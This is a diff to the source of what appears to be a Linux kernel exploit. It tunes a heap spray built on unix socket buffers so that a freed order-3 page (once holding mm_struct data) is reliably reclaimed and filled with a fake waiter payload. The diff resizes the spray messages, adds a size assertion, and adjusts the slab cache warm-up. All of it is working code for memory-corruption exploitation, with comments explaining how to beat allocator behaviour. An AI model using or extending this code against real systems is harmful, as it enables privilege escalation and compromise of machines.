@@ -73,6 +73,17 @@ namespace {
      * identical SKBs makes the target page's payload deterministic again. */
     constexpr size_t kReclaimMsgsTarget = 1400;
     constexpr size_t kReclaimSocketPairs = 32;
+    /* A 0x8e80-byte unix stream message is split into exactly one skb with a
+     * 3712-byte kmalloc-4k linear head and a single order-3 frag
+     * (UNIX_SKB_FRAGS_SZ is 0x8000 here).  Keeping the message at this size
+     * avoids the second skb's order-2/order-1/order-0 fragments: when a freed
+     * target slab has coalesced to a higher buddy order, those lower-order
+     * allocations can split and steal the target order-3 page before the next
+     * order-3 payload send, leaving stale mm_struct contents in the page. */
+    constexpr size_t kReclaimMessageBytes = SKB_DATA_DELTA + 0x8000;
+    static_assert(kPairBaseOff + (kMaxPairs - 1) * kPairStride + 0x90 <=
+                          kReclaimMessageBytes,
+                  "fake waiter payload must fit in one order-3 frag");
 
     constexpr uint64_t kMapMagic1 = 0x1111222233334444ULL;
     constexpr uint64_t kMapMagic2 = 0x5555666677778888ULL;
@@ -321,11 +332,10 @@ namespace {
         return sv[0];
     }
 
-    /* Pre-allocate partially-free kmalloc-4k/kmalloc-1k slabs and keep half
-     * of their SKB head objects pinned.  Large SKB sends need one 4K linear
-     * head and one 1K second-chunk head each; without this warm-up those
-     * caches can allocate fresh order-3 slabs from the buddy allocator during
-     * the reclaim burst and steal the target page before the frag allocation. */
+    /* Pre-allocate partially-free kmalloc-4k slabs and keep half of their SKB
+     * head objects pinned.  Each reclaim send needs one 4K linear head;
+     * without this warm-up that cache could allocate fresh order-3 slabs from
+     * the buddy allocator during the reclaim burst and steal the target page. */
     void warm_skb_header_caches(unsigned char *scratch) {
         std::memset(scratch, 0, 4096);
         auto warm_group = [&](size_t bytes, size_t rounds, size_t per_socket) {
@@ -376,11 +386,9 @@ namespace {
             }
         };
         /* 4K SKB linear heads: one object per socket per round keeps each
-         * 8-object slab pinned by half the peers. */
-        warm_group(3712, 350, 1);
-        /* 1K second-chunk heads: four objects per socket per round fills each
-         * 32-object slab evenly across the eight peers. */
-        warm_group(384, 85, 4);
+         * 8-object slab pinned by half the peers.  Free 1440 heads for the
+         * 1400-message reclaim burst (plus margin). */
+        warm_group(3712, 360, 1);
     }
 
     void create_reclaim_pool() {
@@ -862,13 +870,13 @@ namespace {
 
         struct iovec iov {};
         iov.iov_base = skb_buffer.get();
-        iov.iov_len = SKB_SEND_SIZE;
+        iov.iov_len = kReclaimMessageBytes;
         struct msghdr msg {};
         msg.msg_iov = &iov;
         msg.msg_iovlen = 1;
 
         const ssize_t shaped = sendmsg(shaping[0], &msg, 0);
-        if (shaped != static_cast<ssize_t>(SKB_SEND_SIZE)) {
+        if (shaped != static_cast<ssize_t>(kReclaimMessageBytes)) {
             pr_warning("[select-spray] shaping sendmsg ret=%zd errno=%d\n", shaped, errno);
         }
         warm_skb_header_caches(skb_buffer.get());
